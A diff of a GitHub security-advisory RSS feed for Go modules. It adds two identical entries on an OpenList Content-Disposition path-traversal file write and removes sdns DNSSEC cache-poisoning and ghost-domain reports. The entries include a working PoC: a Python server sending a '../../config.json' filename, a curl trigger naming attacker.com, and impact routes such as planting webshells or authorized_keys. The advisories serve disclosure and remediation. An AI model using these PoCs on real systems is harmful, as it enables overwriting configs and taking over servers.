@@ -2,7 +2,7 @@
 <feed xmlns="http://www.w3.org/2005/Atom">
     <id>https://azu.github.io/github-advisory-database-rss/go.rss</id>
     <title>Security Advisory for Go modules</title>
-    <updated>2026-12-18T10:09:39.684Z</updated>
+    <updated>2026-12-18T16:31:56.533Z</updated>
     <generator>github-advisory-database-rss</generator>
     <link rel="alternate" href="https://github.com/advisories?query=type%3Areviewed+ecosystem%3Ago"/>
     <subtitle>Security Advisory for Go modules on GitHub</subtitle>
@@ -11,6 +11,260 @@
     <category term="HIGH"/>
     <category term="MODERATE"/>
     <category term="LOW"/>
+    <entry>
+        <title type="html"><![CDATA[[github.com/OpenListTeam/OpenList/v4] OpenList: Authenticated arbitrary file write via Content-Disposition path traversal in SimpleHttp offline-download tool]]></title>
+        <id>https://github.com/advisories/GHSA-h6cj-26g5-67fv</id>
+        <link href="https://github.com/advisories/GHSA-h6cj-26g5-67fv"/>
+        <updated>2026-12-18T15:42:00.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p>Alist's offline-download feature (<code>POST /api/fs/add_offline_download</code> with <code>tool: "SimpleHttp"</code>) accepts an attacker-supplied URL, fetches it, and saves the bytes under a per-task temp directory before transferring to the user's destination storage. The temp filename is taken from the response's <code>Content-Disposition</code> header (attacker-controlled when the URL points to an attacker HTTP server), passed verbatim to <code>filepath.Join(tempDir, filename)</code>, and written via <code>os.Create</code> with no containment check. Go's <code>filepath.Join</code> calls <code>Clean</code> on the result, which collapses <code>..</code> segments and lets the attacker traverse out of <code>tempDir</code> to write any file the alist process can write.</p>
+<p>A non-admin user with <code>PermAddOfflineDownload</code> permission on any path is sufficient.</p>
+<h3 id="affected-code">Affected code</h3>
+<p><code>internal/offline_download/http/util.go</code> — filename returned verbatim from header:</p>
+<pre><code class="language-go">func parseFilenameFromContentDisposition(contentDisposition string) (string, error) {
+    if contentDisposition == "" {
+        return "", fmt.Errorf("Content-Disposition is empty")
+    }
+    _, params, err := mime.ParseMediaType(contentDisposition)
+    if err != nil {
+        return "", err
+    }
+    filename := params["filename"]
+    if filename == "" {
+        return "", fmt.Errorf("filename not found in Content-Disposition: [%s]", contentDisposition)
+    }
+    return filename, nil   // ← no traversal stripping
+}
+</code></pre>
+<p><code>internal/offline_download/http/client.go</code> (<code>SimpleHttp.Run</code>):</p>
+<pre><code class="language-go">filename := path.Base(urlPath)                                         // safe
+if n, err := parseFilenameFromContentDisposition(resp.Header.Get("Content-Disposition")); err == nil {
+    filename = n                                                       // UNSAFE — no sanitization
+}
+_ = os.MkdirAll(task.TempDir, os.ModePerm)
+filePath := filepath.Join(task.TempDir, filename)                      // filepath.Join calls Clean; "../" escapes tempDir
+file, err := os.Create(filePath)                                       // arbitrary file create+truncate
+_, _ = utils.CopyWithCtx(task.Ctx(), file, resp.Body, fileSize, task.SetProgress)
+</code></pre>
+<p><code>server/handles/offline_download.go</code> (<code>AddOfflineDownload</code>) is mounted under normal user auth (not <code>AuthAdmin</code>). The only permission check is <code>common.HasPermission(perm, common.PermAddOfflineDownload)</code>.</p>
+<p>Note: <code>tryPutUrl</code> in <code>internal/offline_download/tool/add.go</code> is a partial bypass for cloud-storage destinations whose driver implements <code>PutURL</code> (e.g., 115 Cloud, PikPak, Thunder). For the local-storage driver — the most common target — <code>tryPutUrl</code> returns <code>errs.NotImplement</code> and execution falls through to the vulnerable <code>SimpleHttp.Run</code> path.</p>
+<h3 id="poc">PoC</h3>
+<ol>
+<li>Attacker has any alist account with <code>PermAddOfflineDownload</code> on some path it can write to (e.g. <code>/somefolder</code>).</li>
+<li>Attacker hosts a small HTTP listener:</li>
+</ol>
+<pre><code class="language-python">from http.server import BaseHTTPRequestHandler, HTTPServer
+PAYLOAD = b"any_attacker_controlled_bytes\n"
+TRAVERSAL = "../../config.json"   # destination path under /opt/alist/data/
+class H(BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200)
+        self.send_header("Content-Disposition", f'attachment; filename="{TRAVERSAL}"')
+        self.send_header("Content-Length", str(len(PAYLOAD)))
+        self.end_headers()
+        self.wfile.write(PAYLOAD)
+HTTPServer(("0.0.0.0", 80), H).serve_forever()
+</code></pre>
+<ol start="3">
+<li>Trigger:</li>
+</ol>
+<pre><code class="language-bash">curl -X POST 'http://victim-alist.example/api/fs/add_offline_download' \
+  -H 'Authorization: &lt;session-token&gt;' \
+  -H 'Content-Type: application/json' \
+  -d '{"urls":["http://attacker.com/payload"],"tool":"SimpleHttp","path":"/somefolder","delete_policy":"delete_never"}'
+</code></pre>
+<ol start="4">
+<li>Server-side: <code>tempDir = /opt/alist/data/temp/SimpleHttp/&lt;uuid&gt;</code>. <code>filename = "../../config.json"</code>. <code>filePath = filepath.Join(tempDir, filename)</code> cleans to <code>/opt/alist/data/config.json</code>. <code>os.Create</code> truncates the existing config; the response body is streamed in.</li>
+</ol>
+<h3 id="impact">Impact</h3>
+<p>The minimal, deployment-agnostic guarantee is: the attacker can cause the application to create or overwrite files whose parent directory exists, with content of their choice, <strong>as the alist process</strong> (PUID=0 in default Docker). Because the vulnerable code ultimately calls <code>os.Create</code> on the attacker-controlled resolved path, existing files may be truncated and replaced when the target already exists. Concrete impact paths include:</p>
+<ul>
+<li><strong>Replace <code>/opt/alist/data/config.json</code></strong> with attacker config (alternative JwtSecret, admin password hash, allowed origins) — admin takeover on next restart / config-reload hook.</li>
+<li><strong>Drop a webshell</strong> into a writable docroot served by a sibling web server (environment-dependent).</li>
+<li><strong>Truncate the alist binary</strong> at <code>/opt/alist/alist</code> (Linux permits overwriting an executing binary on most filesystems) — next start runs attacker's binary.</li>
+<li><strong>Write <code>authorized_keys</code></strong> if a host volume bind-mounts e.g. <code>/root/.ssh</code> and that directory exists.</li>
+</ul>
+<p>Caveat: the parent directory of the target must already exist; <code>os.Create</code> does not <code>mkdir -p</code> intermediate components. This still leaves many high-impact targets reachable on default deployments.</p>
+<h3 id="adversarial-review-notes">Adversarial review notes</h3>
+<ul>
+<li><code>filepath.Join</code> <em>does</em> collapse <code>..</code> (Go semantics confirmed via stdlib).</li>
+<li>No containment check exists after the join.</li>
+<li><code>mime.ParseMediaType</code> does not strip path separators or <code>..</code> from <code>filename</code> or RFC 5987 <code>filename*</code>.</li>
+<li>The resolved path is opened using <code>os.Create</code>, which truncates existing files and therefore permits overwrite in addition to creation when the target path already exists.</li>
+<li><code>SimpleHttp</code> is registered by default (<code>internal/offline_download/all.go</code>).</li>
+<li>The route is <em>not</em> <code>AuthAdmin</code>-gated.</li>
+<li>Default guest is disabled (perm 0); this requires a user with <code>PermAddOfflineDownload</code>.</li>
+</ul>
+<h3 id="remediation">Remediation</h3>
+<p>Minimal patch in <code>internal/offline_download/http/util.go</code>:</p>
+<pre><code class="language-go">filename = filepath.Base(filename)
+if filename == "" || filename == "." || filename == ".." || !filepath.IsLocal(filename) {
+    return "", fmt.Errorf("invalid filename in Content-Disposition: [%s]", contentDisposition)
+}
+return filename, nil
+</code></pre>
+<p>Defense-in-depth in <code>internal/offline_download/http/client.go</code> after computing <code>filePath</code>:</p>
+<pre><code class="language-go">cleanTempDir := filepath.Clean(task.TempDir) + string(filepath.Separator)
+if !strings.HasPrefix(filepath.Clean(filePath)+string(filepath.Separator), cleanTempDir) {
+    return fmt.Errorf("filename escapes temp dir")
+}
+</code></pre>
+<p>Additionally, file creation should reject existing targets (or use an equivalent exclusive-create mechanism) to prevent accidental or attacker-controlled overwrites when a chosen filename resolves to an existing file.</p>
+<pre><code class="language-go">if _, err := os.Stat(filePath); err == nil {
+    return fmt.Errorf("file already exists")
+}
+</code></pre>
+<p>The same Content-Disposition / URL-derived filename trust pattern should be reviewed in the other offline-download tools under <code>internal/offline_download/{aria2,qbit,transmission,115,pikpak,thunder}/</code> for consistency.</p>
+<h3 id="inherited-from-upstream">Inherited from upstream</h3>
+<p>This bug is inherited from upstream alist/alist-org/alist. Sister advisories are being filed against AlistGo/alist (the active downstream) and alist-org/alist (the original tree).</p>
+<h3 id="cross-reference">Cross-reference</h3>
+<p>This is a different code path from the previously fixed CVE-2026-25161 (GHSA-x4q4-7phh-42j9, fsmanage/fsbatch path traversal patched in v3.57.0). The offline-download <code>SimpleHttp</code> downloader was not in scope of that fix; the vulnerable code is on <code>main</code> HEAD as of the time of this report (verified against the openlistteam/openlist tree's <code>internal/offline_download/http/client.go</code> retrieved 2026-05-09 — the SimpleHttp.Run function still calls <code>parseFilenameFromContentDisposition</code> and uses the result verbatim with <code>filepath.Join(task.TempDir, filename)</code>. OpenList's variant adds a <code>strings.Trim(filename, "/")</code> call which strips leading/trailing slashes but does NOT block <code>..</code> traversal segments — so the bug remains exploitable.)</p>
+<h3 id="credit">Credit</h3>
+<p>Discovered during a cross-target meta-sweep on path-traversal in file-upload / download pipelines. Static review of public source; no live exploitation.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/OpenListTeam/OpenList/security/advisories/GHSA-h6cj-26g5-67fv">https://github.com/OpenListTeam/OpenList/security/advisories/GHSA-h6cj-26g5-67fv</a></li>
+<li><a href="https://github.com/OpenListTeam/OpenList/commit/9cc5dd969b9833c8cb4e14c338c3571dfdbe2108">https://github.com/OpenListTeam/OpenList/commit/9cc5dd969b9833c8cb4e14c338c3571dfdbe2108</a></li>
+<li><a href="https://github.com/OpenListTeam/OpenList/releases/tag/v4.2.3">https://github.com/OpenListTeam/OpenList/releases/tag/v4.2.3</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-75602">https://nvd.nist.gov/vuln/detail/CVE-2026-75602</a></li>
+<li><a href="https://github.com/advisories/GHSA-h6cj-26g5-67fv">https://github.com/advisories/GHSA-h6cj-26g5-67fv</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-h6cj-26g5-67fv</uri>
+        </author>
+        <category label="severity" term="MODERATE"/>
+        <published>2026-09-03T17:37:20.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[github.com/OpenListTeam/OpenList] OpenList: Authenticated arbitrary file write via Content-Disposition path traversal in SimpleHttp offline-download tool]]></title>
+        <id>https://github.com/advisories/GHSA-h6cj-26g5-67fv</id>
+        <link href="https://github.com/advisories/GHSA-h6cj-26g5-67fv"/>
+        <updated>2026-12-18T15:42:00.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p>Alist's offline-download feature (<code>POST /api/fs/add_offline_download</code> with <code>tool: "SimpleHttp"</code>) accepts an attacker-supplied URL, fetches it, and saves the bytes under a per-task temp directory before transferring to the user's destination storage. The temp filename is taken from the response's <code>Content-Disposition</code> header (attacker-controlled when the URL points to an attacker HTTP server), passed verbatim to <code>filepath.Join(tempDir, filename)</code>, and written via <code>os.Create</code> with no containment check. Go's <code>filepath.Join</code> calls <code>Clean</code> on the result, which collapses <code>..</code> segments and lets the attacker traverse out of <code>tempDir</code> to write any file the alist process can write.</p>
+<p>A non-admin user with <code>PermAddOfflineDownload</code> permission on any path is sufficient.</p>
+<h3 id="affected-code">Affected code</h3>
+<p><code>internal/offline_download/http/util.go</code> — filename returned verbatim from header:</p>
+<pre><code class="language-go">func parseFilenameFromContentDisposition(contentDisposition string) (string, error) {
+    if contentDisposition == "" {
+        return "", fmt.Errorf("Content-Disposition is empty")
+    }
+    _, params, err := mime.ParseMediaType(contentDisposition)
+    if err != nil {
+        return "", err
+    }
+    filename := params["filename"]
+    if filename == "" {
+        return "", fmt.Errorf("filename not found in Content-Disposition: [%s]", contentDisposition)
+    }
+    return filename, nil   // ← no traversal stripping
+}
+</code></pre>
+<p><code>internal/offline_download/http/client.go</code> (<code>SimpleHttp.Run</code>):</p>
+<pre><code class="language-go">filename := path.Base(urlPath)                                         // safe
+if n, err := parseFilenameFromContentDisposition(resp.Header.Get("Content-Disposition")); err == nil {
+    filename = n                                                       // UNSAFE — no sanitization
+}
+_ = os.MkdirAll(task.TempDir, os.ModePerm)
+filePath := filepath.Join(task.TempDir, filename)                      // filepath.Join calls Clean; "../" escapes tempDir
+file, err := os.Create(filePath)                                       // arbitrary file create+truncate
+_, _ = utils.CopyWithCtx(task.Ctx(), file, resp.Body, fileSize, task.SetProgress)
+</code></pre>
+<p><code>server/handles/offline_download.go</code> (<code>AddOfflineDownload</code>) is mounted under normal user auth (not <code>AuthAdmin</code>). The only permission check is <code>common.HasPermission(perm, common.PermAddOfflineDownload)</code>.</p>
+<p>Note: <code>tryPutUrl</code> in <code>internal/offline_download/tool/add.go</code> is a partial bypass for cloud-storage destinations whose driver implements <code>PutURL</code> (e.g., 115 Cloud, PikPak, Thunder). For the local-storage driver — the most common target — <code>tryPutUrl</code> returns <code>errs.NotImplement</code> and execution falls through to the vulnerable <code>SimpleHttp.Run</code> path.</p>
+<h3 id="poc">PoC</h3>
+<ol>
+<li>Attacker has any alist account with <code>PermAddOfflineDownload</code> on some path it can write to (e.g. <code>/somefolder</code>).</li>
+<li>Attacker hosts a small HTTP listener:</li>
+</ol>
+<pre><code class="language-python">from http.server import BaseHTTPRequestHandler, HTTPServer
+PAYLOAD = b"any_attacker_controlled_bytes\n"
+TRAVERSAL = "../../config.json"   # destination path under /opt/alist/data/
+class H(BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200)
+        self.send_header("Content-Disposition", f'attachment; filename="{TRAVERSAL}"')
+        self.send_header("Content-Length", str(len(PAYLOAD)))
+        self.end_headers()
+        self.wfile.write(PAYLOAD)
+HTTPServer(("0.0.0.0", 80), H).serve_forever()
+</code></pre>
+<ol start="3">
+<li>Trigger:</li>
+</ol>
+<pre><code class="language-bash">curl -X POST 'http://victim-alist.example/api/fs/add_offline_download' \
+  -H 'Authorization: &lt;session-token&gt;' \
+  -H 'Content-Type: application/json' \
+  -d '{"urls":["http://attacker.com/payload"],"tool":"SimpleHttp","path":"/somefolder","delete_policy":"delete_never"}'
+</code></pre>
+<ol start="4">
+<li>Server-side: <code>tempDir = /opt/alist/data/temp/SimpleHttp/&lt;uuid&gt;</code>. <code>filename = "../../config.json"</code>. <code>filePath = filepath.Join(tempDir, filename)</code> cleans to <code>/opt/alist/data/config.json</code>. <code>os.Create</code> truncates the existing config; the response body is streamed in.</li>
+</ol>
+<h3 id="impact">Impact</h3>
+<p>The minimal, deployment-agnostic guarantee is: the attacker can cause the application to create or overwrite files whose parent directory exists, with content of their choice, <strong>as the alist process</strong> (PUID=0 in default Docker). Because the vulnerable code ultimately calls <code>os.Create</code> on the attacker-controlled resolved path, existing files may be truncated and replaced when the target already exists. Concrete impact paths include:</p>
+<ul>
+<li><strong>Replace <code>/opt/alist/data/config.json</code></strong> with attacker config (alternative JwtSecret, admin password hash, allowed origins) — admin takeover on next restart / config-reload hook.</li>
+<li><strong>Drop a webshell</strong> into a writable docroot served by a sibling web server (environment-dependent).</li>
+<li><strong>Truncate the alist binary</strong> at <code>/opt/alist/alist</code> (Linux permits overwriting an executing binary on most filesystems) — next start runs attacker's binary.</li>
+<li><strong>Write <code>authorized_keys</code></strong> if a host volume bind-mounts e.g. <code>/root/.ssh</code> and that directory exists.</li>
+</ul>
+<p>Caveat: the parent directory of the target must already exist; <code>os.Create</code> does not <code>mkdir -p</code> intermediate components. This still leaves many high-impact targets reachable on default deployments.</p>
+<h3 id="adversarial-review-notes">Adversarial review notes</h3>
+<ul>
+<li><code>filepath.Join</code> <em>does</em> collapse <code>..</code> (Go semantics confirmed via stdlib).</li>
+<li>No containment check exists after the join.</li>
+<li><code>mime.ParseMediaType</code> does not strip path separators or <code>..</code> from <code>filename</code> or RFC 5987 <code>filename*</code>.</li>
+<li>The resolved path is opened using <code>os.Create</code>, which truncates existing files and therefore permits overwrite in addition to creation when the target path already exists.</li>
+<li><code>SimpleHttp</code> is registered by default (<code>internal/offline_download/all.go</code>).</li>
+<li>The route is <em>not</em> <code>AuthAdmin</code>-gated.</li>
+<li>Default guest is disabled (perm 0); this requires a user with <code>PermAddOfflineDownload</code>.</li>
+</ul>
+<h3 id="remediation">Remediation</h3>
+<p>Minimal patch in <code>internal/offline_download/http/util.go</code>:</p>
+<pre><code class="language-go">filename = filepath.Base(filename)
+if filename == "" || filename == "." || filename == ".." || !filepath.IsLocal(filename) {
+    return "", fmt.Errorf("invalid filename in Content-Disposition: [%s]", contentDisposition)
+}
+return filename, nil
+</code></pre>
+<p>Defense-in-depth in <code>internal/offline_download/http/client.go</code> after computing <code>filePath</code>:</p>
+<pre><code class="language-go">cleanTempDir := filepath.Clean(task.TempDir) + string(filepath.Separator)
+if !strings.HasPrefix(filepath.Clean(filePath)+string(filepath.Separator), cleanTempDir) {
+    return fmt.Errorf("filename escapes temp dir")
+}
+</code></pre>
+<p>Additionally, file creation should reject existing targets (or use an equivalent exclusive-create mechanism) to prevent accidental or attacker-controlled overwrites when a chosen filename resolves to an existing file.</p>
+<pre><code class="language-go">if _, err := os.Stat(filePath); err == nil {
+    return fmt.Errorf("file already exists")
+}
+</code></pre>
+<p>The same Content-Disposition / URL-derived filename trust pattern should be reviewed in the other offline-download tools under <code>internal/offline_download/{aria2,qbit,transmission,115,pikpak,thunder}/</code> for consistency.</p>
+<h3 id="inherited-from-upstream">Inherited from upstream</h3>
+<p>This bug is inherited from upstream alist/alist-org/alist. Sister advisories are being filed against AlistGo/alist (the active downstream) and alist-org/alist (the original tree).</p>
+<h3 id="cross-reference">Cross-reference</h3>
+<p>This is a different code path from the previously fixed CVE-2026-25161 (GHSA-x4q4-7phh-42j9, fsmanage/fsbatch path traversal patched in v3.57.0). The offline-download <code>SimpleHttp</code> downloader was not in scope of that fix; the vulnerable code is on <code>main</code> HEAD as of the time of this report (verified against the openlistteam/openlist tree's <code>internal/offline_download/http/client.go</code> retrieved 2026-05-09 — the SimpleHttp.Run function still calls <code>parseFilenameFromContentDisposition</code> and uses the result verbatim with <code>filepath.Join(task.TempDir, filename)</code>. OpenList's variant adds a <code>strings.Trim(filename, "/")</code> call which strips leading/trailing slashes but does NOT block <code>..</code> traversal segments — so the bug remains exploitable.)</p>
+<h3 id="credit">Credit</h3>
+<p>Discovered during a cross-target meta-sweep on path-traversal in file-upload / download pipelines. Static review of public source; no live exploitation.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/OpenListTeam/OpenList/security/advisories/GHSA-h6cj-26g5-67fv">https://github.com/OpenListTeam/OpenList/security/advisories/GHSA-h6cj-26g5-67fv</a></li>
+<li><a href="https://github.com/OpenListTeam/OpenList/commit/9cc5dd969b9833c8cb4e14c338c3571dfdbe2108">https://github.com/OpenListTeam/OpenList/commit/9cc5dd969b9833c8cb4e14c338c3571dfdbe2108</a></li>
+<li><a href="https://github.com/OpenListTeam/OpenList/releases/tag/v4.2.3">https://github.com/OpenListTeam/OpenList/releases/tag/v4.2.3</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-75602">https://nvd.nist.gov/vuln/detail/CVE-2026-75602</a></li>
+<li><a href="https://github.com/advisories/GHSA-h6cj-26g5-67fv">https://github.com/advisories/GHSA-h6cj-26g5-67fv</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-h6cj-26g5-67fv</uri>
+        </author>
+        <category label="severity" term="MODERATE"/>
+        <published>2026-09-03T17:37:20.000Z</published>
+    </entry>
     <entry>
         <title type="html"><![CDATA[[github.com/argoproj/argo-cd/v2] Unauthenticated Access to sensitive settings in Argo CD]]></title>
         <id>https://github.com/advisories/GHSA-87p9-x75h-p4j2</id>
@@ -1412,562 +1666,5 @@ YAMLToJSON <code>(directly, or via any go-openapi/go-swagger consumer that   val
         </author>
         <category label="severity" term="HIGH"/>
         <published>2026-12-11T22:14:20.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[github.com/semihalev/sdns] sdns: CD-bit query poisons shared cache - Bogus records served to validating (CD=0) clients]]></title>
-        <id>https://github.com/advisories/GHSA-g5mh-6738-qgh9</id>
-        <link href="https://github.com/advisories/GHSA-g5mh-6738-qgh9"/>
-        <updated>2026-12-11T17:58:40.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>A validating sdns instance (dnssec = "on") does not isolate the DNSSEC validation state of cached data across the CD (Checking Disabled) bit. A single query with CD=1 for a Bogus (validation-failing) name causes sdns to cache the unvalidated answer and then serve it as NOERROR to subsequent CD=0 queries — which, per DNSSEC, must receive SERVFAIL.</p>
-<p>The effect is a DNSSEC downgrade / cache-poisoning primitive: on any resolver shared by more than one client, a client that sends CD=1 (or an attacker able to send queries to the resolver) can suppress DNSSEC validation for other clients who did not ask for it.</p>
-<h3 id="affected-version">Affected version</h3>
-<ul>
-<li>Confirmed on sdns 1.7.2 (tested via the c1982/sdns:1.7.2 image).</li>
-</ul>
-<h3 id="poc">PoC</h3>
-<p>Minimal validating config sdns.conf:</p>
-<pre><code>bind = ":53"
-dnssec = "on"
-# root trust anchors auto-bootstrap on first start
-</code></pre>
-<p>Start a fresh instance (cold cache):</p>
-<pre><code>docker run --rm -d --name sdns \
--p 127.0.0.1:1053:53/udp -p 127.0.0.1:1053:53/tcp \
--v "$PWD/sdns.conf:/sdns.conf:ro" c1982/sdns:1.7.2
-sleep 6   # let trust anchors bootstrap
-</code></pre>
-<p>Test domain: dnssec-failed.org (Verisign's deliberately-Bogus DNSSEC test zone; brokendnssec.net reproduces identically).</p>
-<p>Baseline — cold cache, CD=0 (proves sdns validates):</p>
-<pre><code>dig @127.0.0.1 -p 1053 dnssec-failed.org A +noall +comment
-# → status: SERVFAIL      ✅ correctly rejects Bogus
-</code></pre>
-<p>Poisoning — fresh cold cache, CD=1 first, then CD=0:</p>
-<pre><code># recreate the container to guarantee a cold cache, then:
-dig @127.0.0.1 -p 1053 dnssec-failed.org A +cd  +noall +comment   # attacker/opt-out query
-# → status: NOERROR       (expected: CD=1 suppresses SERVFAIL for THIS client)
-
-dig @127.0.0.1 -p 1053 dnssec-failed.org A       +noall +comment   # victim, validating
-# → status: NOERROR       ❌ BUG: must be SERVFAIL
-</code></pre>
-<h2 id="expected-vs-actual">Expected vs actual</h2>
-<table>
-<thead>
-<tr>
-<th>Query (same cold cache)</th>
-<th>Expected</th>
-<th>sdns 1.7.2 actual</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>CD=0, Bogus name</td>
-<td>SERVFAIL</td>
-<td>SERVFAIL ✅</td>
-</tr>
-<tr>
-<td>CD=1, Bogus name (poison)</td>
-<td>NOERROR (answer returned to this client)</td>
-<td>NOERROR ✅</td>
-</tr>
-<tr>
-<td>CD=0, Bogus name (victim, after CD=1)</td>
-<td><strong>SERVFAIL</strong></td>
-<td><strong>NOERROR</strong> ❌</td>
-</tr>
-</tbody></table>
-<p>The victim's answer is served from cache (countdown TTL, no re-validation).</p>
-<h2 id="comparison--knot-resolver-640-correct-behavior">Comparison — Knot Resolver 6.4.0 (correct behavior)</h2>
-<p>Identical procedure, same test domains:</p>
-<table>
-<thead>
-<tr>
-<th>Query</th>
-<th>Knot 6.4.0</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>CD=1 (poison)</td>
-<td>NOERROR (answer to the CD client)</td>
-</tr>
-<tr>
-<td>CD=0 (victim)</td>
-<td><strong>SERVFAIL</strong> ✅</td>
-</tr>
-</tbody></table>
-<p>Knot validates regardless of CD, stores the Bogus verdict with the cache entry, returns the data only to the CD client, and still SERVFAILs validating clients. That's the target behavior.</p>
-<h3 id="impact">Impact</h3>
-<ul>
-<li>Security impact: defeats DNSSEC validation for validating clients. A Bogus answer (e.g. forged/tampered records that fail validation) accepted via CD=1 becomes cached and is then handed to CD=0 clients as if valid.</li>
-<li>Preconditions: the ability to send queries to the resolver (any client of a shared/open resolver), and a target name that is Bogus. No on-path position beyond being a client of the resolver is required.</li>
-<li>Roughly High in shared-resolver deployments; I'd suggest something like CVSS:3.1 AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N (integrity of DNS answers for third-party clients), adjust to your model.</li>
-</ul>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/semihalev/sdns/security/advisories/GHSA-g5mh-6738-qgh9">https://github.com/semihalev/sdns/security/advisories/GHSA-g5mh-6738-qgh9</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-85998">https://nvd.nist.gov/vuln/detail/CVE-2026-85998</a></li>
-<li><a href="https://github.com/semihalev/sdns/pull/505">https://github.com/semihalev/sdns/pull/505</a></li>
-<li><a href="https://github.com/semihalev/sdns/commit/4a639ea607340658897f3b40a4fdd37001c34f9d">https://github.com/semihalev/sdns/commit/4a639ea607340658897f3b40a4fdd37001c34f9d</a></li>
-<li><a href="https://github.com/semihalev/sdns/releases/tag/v1.7.3">https://github.com/semihalev/sdns/releases/tag/v1.7.3</a></li>
-<li><a href="https://github.com/advisories/GHSA-g5mh-6738-qgh9">https://github.com/advisories/GHSA-g5mh-6738-qgh9</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-g5mh-6738-qgh9</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-11T17:58:38.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[github.com/semihalev/sdns] sdns: Ghost-domain attack with prefetch after parent delegation withdrawal]]></title>
-        <id>https://github.com/advisories/GHSA-mqfw-f48p-2vc8</id>
-        <link href="https://github.com/advisories/GHSA-mqfw-f48p-2vc8"/>
-        <updated>2026-12-11T17:54:46.000Z</updated>
-        <content type="html"><![CDATA[<h2 id="summary">Summary</h2>
-<p>There appears to be a ghost-domain behavior in SDNS when cache prefetch is enabled.</p>
-<p>In a local Docker lab, after the parent zone had already withdrawn the delegation for <code>loop.ghostzone.</code> and was returning <code>NXDOMAIN</code> for descendants, SDNS still refreshed the former child-side <code>NS</code> RRset from the old child authoritative server and continued returning positive answers below the withdrawn child.</p>
-<p>The key observation is that the refresh/prefetch path did not go back to the parent authority to confirm that <code>loop.ghostzone.</code> was still delegated. Instead, SDNS reused the cached nameserver information for <code>loop.ghostzone.</code> and sent the refresh query to the former child server.</p>
-<p>Generative AI tools were used for lab automation and report drafting, but the behavior was manually verified in a Docker lab before writing this issue.</p>
-<h2 id="tested-version">Tested version</h2>
-<pre><code class="language-text">sdns v1.7.2
-go version: go1.26.5
-platform: linux/arm64
-</code></pre>
-<p>The GitHub release/tag checked during the test was:</p>
-<pre><code class="language-text">tag: v1.7.2
-commit: 5c33725d7cf8d01a30465fd0db63bf1dbba5f326
-release: https://github.com/semihalev/sdns/releases/tag/v1.7.2
-</code></pre>
-<h2 id="preconditions-and-assumptions">Preconditions and assumptions</h2>
-<p>This report is based on a controlled resolver lab, not an Internet-wide claim about all deployments.</p>
-<p>The confirmed reproduction used these conditions:</p>
-<ul>
-<li>SDNS is acting as a recursive resolver with caching enabled.</li>
-<li><code>prefetch</code> is enabled.</li>
-<li>DNSSEC validation is disabled for the synthetic test namespace.</li>
-<li>QNAME minimization is disabled in the lab (<code>qname_min_level = 0</code>).</li>
-<li>The former child authoritative server remains reachable after the parent withdraws the delegation.</li>
-<li>The former child can delay <code>NS</code> responses so that refresh timing crosses the prior lease boundary.</li>
-<li>The lab uses synthetic root, parent, and child authorities inside one Docker network.</li>
-</ul>
-<p>The attacker model in this lab is not spoofing-only. The attacker controls the former child authoritative server and can cause/observe recursive queries. The parent withdrawal behavior is simulated by the lab parent authority.</p>
-<h2 id="impact">Impact</h2>
-<p>The impact is namespace inconsistency after delegation withdrawal:</p>
-<ul>
-<li>The parent zone has withdrawn the child delegation.</li>
-<li>The parent returns <code>NXDOMAIN</code> for names below the removed child.</li>
-<li>SDNS continues to return positive answers below the removed child.</li>
-<li>SDNS refreshes the old <code>loop.ghostzone. NS</code> RRset from the former child authority.</li>
-</ul>
-<p>In the verified run:</p>
-<pre><code class="language-json">{
-  "sdns_version": "sdns v1.7.2\ngo version: go1.26.5\nplatform: linux/arm64",
-  "prefetch_percent": 25,
-  "prefetch_metric_delta": 2.0,
-  "withdraw_after": 5.0,
-  "child_ns_ttl": 12,
-  "child_a_ttl": 12,
-  "refreshes": 2,
-  "ghost_events": 1,
-  "ghost_seen": true,
-  "parent_nxdomain_seen": true,
-  "first_ghost_at": 24.673,
-  "success": true
-}
-</code></pre>
-<p>This is not a resource-exhaustion report. The issue is stale continued resolution below a no-longer-delegated child zone.</p>
-<h2 id="lab-topology">Lab topology</h2>
-<p>The Docker lab has four containers on a private bridge network:</p>
-<pre><code class="language-text">root     synthetic root authority              10.58.0.10:53
-parent   authority for ghostzone.              10.58.0.11:53
-child    former child authority                10.58.0.12:53
-repro    SDNS recursive resolver + test script 10.58.0.13:53
-</code></pre>
-<p>Authoritative behavior:</p>
-<ul>
-<li>The root delegates <code>ghostzone.</code> to <code>ns.ghostzone.</code> at <code>10.58.0.11</code>.</li>
-<li>Before withdrawal, the parent delegates <code>loop.ghostzone.</code> to <code>ns.loop.ghostzone.</code> at <code>10.58.0.12</code> with TTL <code>4</code>.</li>
-<li>After <code>WITHDRAW_AFTER=5.0</code> seconds, the parent returns <code>NXDOMAIN</code> for descendants below <code>loop.ghostzone.</code>.</li>
-<li>The child continues to answer:<ul>
-<li><code>loop.ghostzone. NS</code> with TTL <code>12</code></li>
-<li><code>ns.loop.ghostzone. A</code> as <code>10.58.0.12</code></li>
-<li><code>www.loop.ghostzone. A</code> as <code>192.0.2.55</code> with TTL <code>12</code></li>
-</ul>
-</li>
-<li>The child deliberately delays some <code>loop.ghostzone. NS</code> responses to make the prefetch/refresh race deterministic.</li>
